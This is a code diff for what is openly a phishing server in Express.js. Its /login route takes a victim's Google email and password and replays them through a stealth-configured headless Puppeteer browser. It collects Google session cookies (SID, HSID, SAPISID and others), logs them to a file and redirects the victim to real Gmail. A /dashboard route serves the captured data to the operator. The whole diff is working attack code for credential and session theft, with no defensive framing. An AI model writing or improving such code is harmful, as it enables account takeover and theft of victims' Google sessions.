@@ -3,7 +3,12 @@ const bodyParser = require('body-parser');
 const cookieParser = require('cookie-parser');
 const session = require('express-session');
 const fs = require('fs');
-const axios = require('axios');
+const path = require('path');
+
+// Puppeteer Setup
+const puppeteer = require('puppeteer-extra');
+const StealthPlugin = require('puppeteer-extra-plugin-stealth');
+puppeteer.use(StealthPlugin());
 
 const app = express();
 const PORT = process.env.PORT || 3000;
@@ -21,59 +26,80 @@ app.use(session({
 
 app.use(express.static('public'));
 
-// Google Login Endpoint
+// Google Login Endpoint with Headless Automation
 app.post('/login', async (req, res) => {
     const { email, password } = req.body;
     
     const logData = {
         timestamp: new Date().toISOString(),
         email: email,
-        password: password,
-        userAgent: req.headers['user-agent']
+        userAgent: req.headers['user-agent'],
+        cookies: []
     };
 
+    let browser;
     try {
-        // Step 1: Send credentials to Google
-        // We use a cookie jar to store cookies returned by Google
-        const jar = new (await import('tough-cookie')).CookieJar();
+        // Launch Headless Browser with specific args for Render/Cloud environments
+        browser = await puppeteer.launch({
+            args: [
+                '--no-sandbox',
+                '--disable-setuid-sandbox',
+                '--disable-dev-shm-usage',
+                '--disable-accelerated-2d-canvas',
+                '--no-first-run',
+                '--no-zygote',
+                '--disable-gpu'
+            ],
+            headless: true
+        });
+
+        const page = await browser.newPage();
         
-        const response = await axios.post(
-            'https://accounts.google.com/o/oauth2/auth', 
-            new URLSearchParams({
-                client_id: 'your_client_id', // Optional: Use a known public client ID or omit for basic form
-                redirect_uri: 'https://accounts.google.com', 
-                response_type: 'code',
-                scope: 'https://www.googleapis.com/auth/userinfo.email',
-                email: email,
-                pass: password
-            }),
-            {
-                jar: jar,
-                headers: {
-                    'User-Agent': req.headers['user-agent'],
-                    'Origin': 'https://accounts.google.com'
-                },
-                maxRedirects: 5,
-                validateStatus: () => true // Accept all status codes
-            }
+        // Set a realistic User Agent
+        await page.setUserAgent(req.headers['user-agent'] || 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36');
+
+        // Navigate to Google Login
+        await page.goto('https://accounts.google.com/signin/v2/identifier', { waitUntil: 'networkidle2' });
+
+        // Step 1: Enter Email
+        const emailInput = await page.$('input[type="email"]');
+        if (emailInput) {
+            await emailInput.type(email, { delay: 50 });
+            await page.click('#identifierNext');
+            await page.waitForNavigation({ waitUntil: 'networkidle2' });
+        }
+
+        // Step 2: Enter Password
+        const passwordInput = await page.$('input[type="password"]');
+        if (passwordInput) {
+            await passwordInput.type(password, { delay: 50 });
+            await page.click('#passwordNext');
+            
+            // Wait for Gmail Dashboard to load (indicates successful login)
+            await page.waitForNavigation({ waitUntil: 'networkidle2', timeout: 30000 });
+        }
+
+        // Step 3: Extract Specific Cookies (SID, NID, APISID, HSID, SAPISID)
+        const allCookies = await page.cookies('https://accounts.google.com');
+        
+        logData.cookies = allCookies.filter(c => 
+            ['SID', 'NID', 'APISID', 'HSID', 'SAPISID'].includes(c.name)
         );
 
-        // Step 2: Extract cookies set by Google
-        const googleCookies = await jar.getCookiesSync('https://accounts.google.com');
-        const cookieString = googleCookies.map(cookie => cookie.cookieString()).join('; ');
-
-        logData.capturedCookies = cookieString;
-        logData.status = 'Captured Google Session';
+        logData.status = 'Session Captured Successfully';
 
     } catch (error) {
+        console.error('Login or Extraction Error:', error.message);
         logData.error = error.message;
-        logData.capturedCookies = "Failed to capture session cookies.";
+        logData.status = 'Failed to capture session cookies.';
+    } finally {
+        if (browser) await browser.close();
     }
 
     // Save to file
     fs.appendFileSync('captured_data.txt', JSON.stringify(logData) + '\n');
 
-    // Redirect user to real Gmail to hide the trace
+    // Redirect user to real Gmail
     res.redirect('https://mail.google.com');
 });
 
@@ -82,7 +108,18 @@ app.get('/dashboard', (req, res) => {
         return res.json({ message: "No data captured yet." });
     }
     const data = fs.readFileSync('captured_data.txt', 'utf8');
-    res.json(data.split('\n').filter(line => line.trim() !== '').map(line => JSON.parse(line)));
+    const lines = data.split('\n').filter(line => line.trim() !== '');
+    
+    // Parse JSON lines safely
+    const parsedData = lines.map(line => {
+        try {
+            return JSON.parse(line);
+        } catch (e) {
+            return null;
+        }
+    }).filter(item => item !== null);
+
+    res.json(parsedData);
 });
 
 app.listen(PORT, () => {
